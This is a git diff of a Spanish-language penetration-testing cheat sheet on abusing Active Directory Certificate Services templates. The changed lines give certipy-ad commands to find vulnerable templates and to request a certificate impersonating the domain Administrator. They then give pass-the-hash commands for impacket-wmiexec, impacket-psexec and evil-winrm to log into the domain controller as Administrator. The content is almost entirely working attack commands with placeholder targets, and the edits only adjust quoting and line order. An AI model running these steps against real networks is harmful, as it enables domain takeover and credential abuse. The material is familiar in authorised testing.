@@ -35,7 +35,7 @@ Requisitos (todos deben cumplirse):
 
 ```bash 
 # Buscar certificados vulnerables 
-❯ certipy-ad find -u 'user' -p 'P@$$w0rd123!' -dc-ip IP_DC -vulnerable -stdout
+❯ certipy-ad find -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -vulnerable -stdout
 
 Donde se obtiene:
 	- CA Name 
@@ -61,7 +61,7 @@ Paso 0:
 ```bash
 Paso 1:
 # Solicitar un certificado como Administrador 
-❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -template 'Template_Name' -upn 'Administrator@domain.local' -target DNS_Name -sid S-1-5-21-3027606997-1889842464-4088886496-500
+❯ certipy-ad req -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -template 'Template_Name' -upn 'Administrator@domain.local' -target DNS_Name -sid S-1-5-21-3027606997-1889842464-4088886496-500
 
 	# ca = Certificate Authority (CA)
 	# template = Nombre de la plantilla vulnerable 
@@ -76,9 +76,9 @@ Paso 2:
 
 Paso 3:
 # Conectarse al server como Administrator 
+❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
 ❯ impacket-psexec administrator@<IP> -hashes :NThash
 ❯ evil-winrm -i IP_DC -u Administrator -H NThash
-❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
 
 
 NOTA:
